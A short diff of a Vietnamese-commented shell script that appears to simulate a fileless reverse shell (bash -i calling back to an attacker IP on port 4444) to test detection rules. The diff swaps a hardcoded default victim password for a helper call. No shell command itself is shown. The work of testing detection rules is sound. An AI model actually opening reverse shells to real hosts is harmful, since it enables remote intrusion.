@@ -2,7 +2,7 @@
 # Reverse shell "fileless": victim mở bash -i nối ngược về attacker, không ghi file ra đĩa.
 # -> rule "Reverse shell ..." (critical) + luật C2 cổng nghi ngờ.
 source "$(dirname "$0")/common.sh"
-PASS="${VICTIM_PASSWORD:-Summer2026!}"
+need_victim_password
 ATK="$(python3 -c 'import socket;print(socket.gethostbyname(socket.gethostname()))' 2>/dev/null)"
 PORT=4444
 banner "Reverse shell fileless -> gọi về ${ATK}:${PORT}"
